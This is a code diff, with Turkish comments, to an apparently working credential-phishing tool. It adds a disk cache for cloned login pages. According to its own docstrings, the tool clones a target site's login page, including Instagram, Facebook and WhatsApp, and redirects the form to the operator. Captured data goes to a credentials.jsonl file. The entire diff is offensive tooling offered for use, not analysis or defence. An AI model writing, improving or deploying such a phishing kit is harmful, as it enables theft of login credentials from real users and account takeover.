@@ -35,6 +35,7 @@ import phishing_sablon
 LOG_DIR = os.path.join(os.path.expanduser("~"), ".config", "sql_veyat")
 KAYIT_DOSYASI = os.path.join(LOG_DIR, "credentials.jsonl")
 AYAR_DOSYASI = os.path.join(os.path.dirname(os.path.abspath(__file__)), ".phishing_ayar.json")
+KLON_DIZIN = os.path.join(LOG_DIR, "phishing_klon")  # V2.400.2: klon önbelleği
 VARSAYILAN_PORT = 8080
 UA = {"User-Agent": "Mozilla/5.0 (Linux; Android 16) SQLVEYAT/1.700"}
 
@@ -55,6 +56,63 @@ def ayar_kaydet(ayar):
         return True
     except Exception:
         return False
+
+
+# ═══════════════════════ V2.400.2: KLON ÖNBELLEK SİSTEMİ ═══════════════════════
+def _klon_dosya_yolu(url):
+    """URL'den güvenli dosya adı üret."""
+    import hashlib
+    # URL'yi hash'le — kısa, güvenli dosya adı
+    hash_key = hashlib.md5(url.encode()).hexdigest()[:12]
+    # URL'den marka adı çıkar (opsiyonel, okunabilirlik için)
+    marka = url.split("/")[2].replace(".", "_")[:20] if "/" in url else "klon"
+    return os.path.join(KLON_DIZIN, f"{marka}_{hash_key}.html")
+
+
+def klon_onbellek_kaydet(url, sayfa):
+    """Klon sayfasını diske kaydet."""
+    try:
+        os.makedirs(KLON_DIZIN, exist_ok=True)
+        dosya = _klon_dosya_yolu(url)
+        with open(dosya, "w", encoding="utf-8") as f:
+            f.write(sayfa)
+        return dosya
+    except Exception:
+        return None
+
+
+def klon_onbellek_yukle(url):
+    """Kayıtlı klon sayfasını oku. Yoksa None döner."""
+    try:
+        dosya = _klon_dosya_yolu(url)
+        if os.path.exists(dosya):
+            with open(dosya, encoding="utf-8") as f:
+                return f.read()
+    except Exception:
+        pass
+    return None
+
+
+def klon_onbellek_sil(url):
+    """Kayıtlı klonu sil (yeniden indirmek için)."""
+    try:
+        dosya = _klon_dosya_yolu(url)
+        if os.path.exists(dosya):
+            os.remove(dosya)
+            return True
+    except Exception:
+        pass
+    return False
+
+
+def klon_onbellek_listesi():
+    """Kayıtlı tüm klonları listele."""
+    try:
+        if not os.path.exists(KLON_DIZIN):
+            return []
+        return [f for f in os.listdir(KLON_DIZIN) if f.endswith(".html")]
+    except Exception:
+        return []
 
 SAYFA = """<!DOCTYPE html>
 <html lang="tr"><head><meta charset="utf-8">
@@ -201,11 +259,20 @@ def _mutlaklastir(sayfa, taban):
         _degistir, sayfa, flags=re.I)
 
 
-def klon_al(url):
+def klon_al(url, onbellek_kullan=True):
     """Hedef login sayfasını çek; kaynakları mutlaklaştır, formu bize yönlendir.
+
+    V2.400.2: Önbellek sistemi — ilk seferde indirir, diske kaydeder,
+    sonraki seferlerde internete gitmez.
 
     Boş kabuk dönerse (SPA) None döner; çağıran taraf gömülü şablona düşer.
     """
+    # V2.400.2: Önbellekten yükle (varsa)
+    if onbellek_kullan:
+        onbellek = klon_onbellek_yukle(url)
+        if onbellek:
+            return onbellek
+
     if not requests:
         return None
     # V2.100.0: Instagram/Facebook/WhatsApp masaüstü UA'ya JS kabuğu veya
@@ -395,6 +462,11 @@ def klon_al(url):
         sayfa = re.sub(r"</body>", zorla + "</body>", sayfa, count=1, flags=re.I)
     else:
         sayfa += zorla
+
+    # V2.400.2: Klonu diske kaydet (önbellek)
+    if onbellek_kullan:
+        klon_onbellek_kaydet(url, sayfa)
+
     return sayfa
 
 
